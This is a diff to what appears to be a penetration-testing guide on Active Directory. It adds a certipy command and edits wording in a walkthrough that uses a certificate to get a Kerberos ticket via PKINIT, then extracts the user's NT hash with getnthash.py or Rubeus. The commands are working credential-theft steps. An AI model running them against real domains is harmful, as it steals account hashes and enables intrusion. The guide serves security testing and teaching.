@@ -35,14 +35,19 @@ First, we pass-the-certificate in order to obtain a TGT through PKINIT using `ge
 gettgtpkinit.py -cert-pfx $CERT_FILEPATH $DOMAIN_FQDN/$USER $TGT_FILEPATH
 ```
 
-We import the TGT into our current session, then we use `getnthash.py` to conduct UnPAC-the-Hash. This script automates the process of abusing U2U to re-encrypt the ticket body with the TGT session key, allowing us to decrypt the PAC with the AS-REP encryption key provided by `gettgtpkinit.py` earlier and obtain the hash.
+We import the TGT into our current session, then we use `getnthash.py` to conduct UnPAC the Hash. This script automates the process of abusing U2U to re-encrypt the ticket body with the TGT session key, allowing us to decrypt the PAC with the AS-REP encryption key provided by `gettgtpkinit.py` earlier and obtain the hash.
 ```bash
 export KRB5CCNAME=$PWD/$TGT_FILEPATH
 getnthash.py -key $ASREP_KEY $DOMAIN_FQDN/$USER
 ```
 
+Alternatively, we may use `certipy auth` to automate the process of requesting TGT via PKINIT and extracting the NT hash through UnPAC the Hash.
+```bash
+certipy auth -pfx $CERT_FILEPATH -dc-ip $DC_IP
+```
+
 ### Windows Perspective
-From a Windows system, Rubeus may be used to request a ticket using a certificate. The `/getcredentials` flag tells Rubeus to retrieve the hash inside the PAC using UnPAC-the-Hash.
+From a Windows system, Rubeus may be used to request a TGT . The `/getcredentials` flag tells Rubeus to retrieve the hash inside the PAC using UnPAC-the-Hash.
 ```PowerShell
 .\Rubeus.exe asktgt /getcredentials /user:"TARGET_SAMNAME" /certificate:"BASE64_CERTIFICATE" `
 /password:"CERTIFICATE_PASSWORD" /domain:"FQDN_DOMAIN" /dc:"DOMAIN_CONTROLLER" /show
